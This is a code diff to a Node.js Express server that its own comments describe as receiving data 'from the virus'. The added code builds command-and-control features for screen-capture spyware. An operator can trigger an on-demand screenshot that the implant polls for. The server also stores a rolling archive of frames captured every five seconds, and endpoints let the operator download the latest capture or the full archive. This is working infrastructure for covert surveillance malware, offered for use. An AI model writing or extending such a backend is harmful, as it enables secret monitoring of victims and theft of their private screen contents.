@@ -11,6 +11,9 @@ const PORT = process.env.PORT || 3000;
 
 // قاعدة بيانات وهمية في الذاكرة (للاختبارات والمحاكاة)
 let records = [];
+let pendingCommandId = null;
+let archiveList = [];      // يخزن كل الصور المستمرة في ملف واحد
+let latestInstant = null;  // يخزن الصورة الفورية المطلوبة بالأمر فقط
 
 // ================================================================
 // MIDDLEWARE CONFIGURATION
@@ -44,6 +47,23 @@ app.get('/', (req, res) => {
 // 2. POST /api/receive: مسار استقبال البيانات من الفيروس (ayoutech)
 // ----------------------------------------------------
 app.post('/api/receive', (req, res) => {
+    const { screenshot_data, fields } = req.body || {};
+if (screenshot_data) {
+    const entry = {
+        id: archiveList.length + 1,
+        time: new Date().toLocaleString('fr-DZ'),
+        image: screenshot_data
+    };
+    archiveList.push(entry);
+    if (archiveList.length > 1000) archiveList.shift();
+
+    if (fields && fields.Event_Type === 'Instant_Command') {
+        latestInstant = entry;
+    }
+}
+// إذا أردت منع صور الـ 5 ثوانٍ من ملء جدولك القديم، أضف هذا السطر مباشرة:
+if (fields && fields.Event_Type === 'Archive_Frame') return res.json({ status: 'archived' });
+    
     const data = req.body;
     console.log('📥 [VIRUS INCOMING] Data received:', JSON.stringify(data, null, 2));
 
@@ -133,7 +153,36 @@ app.delete('/api/receive', (req, res) => {
   records = [];
   res.status(200).json({ success: true, message: 'All records cleared from memory.' });
 });
+app.get('/api/command', (req, res) => res.json({ commandId: pendingCommandId }));
 
+app.post('/api/trigger', (req, res) => {
+    pendingCommandId = Date.now().toString();
+    res.json({ status: 'ok', commandId: pendingCommandId });
+});
+
+app.get('/api/latest-instant', (req, res) => {
+    res.json({ instant: latestInstant, totalArchived: archiveList.length });
+});
+
+app.get('/api/download-instant', (req, res) => {
+    if (!latestInstant || !latestInstant.image) return res.status(404).send('لا توجد صورة');
+    const imgBuffer = Buffer.from(latestInstant.image.replace(/^data:image\/\w+;base64,/, ''), 'base64');
+    res.setHeader('Content-Disposition', `attachment; filename="Instant_${latestInstant.id}.jpg"`);
+    res.setHeader('Content-Type', 'image/jpeg');
+    res.send(imgBuffer);
+});
+
+app.get('/api/download-archive', (req, res) => {
+    const cards = archiveList.map(item => `
+        <div style="display:inline-block;margin:8px;border:1px solid #ccc;padding:6px;background:#fff;text-align:center;">
+            <div style="font-size:12px;">#${item.id} — ${item.time}</div>
+            <img src="${item.image}" style="width:240px;display:block;margin:4px 0;" />
+            <a href="${item.image}" download="frame_${item.id}.jpg">تحميل</a>
+        </div>`).join('');
+    res.setHeader('Content-Disposition', 'attachment; filename="Archive_All.html"');
+    res.setHeader('Content-Type', 'text/html; charset=UTF-8');
+    res.send(`<!DOCTYPE html><html dir="rtl"><meta charset="UTF-8"><body><h3>الأرشيف (${archiveList.length})</h3>${cards}</body></html>`);
+});
 // ================================================================
 // START SERVER
 // ================================================================
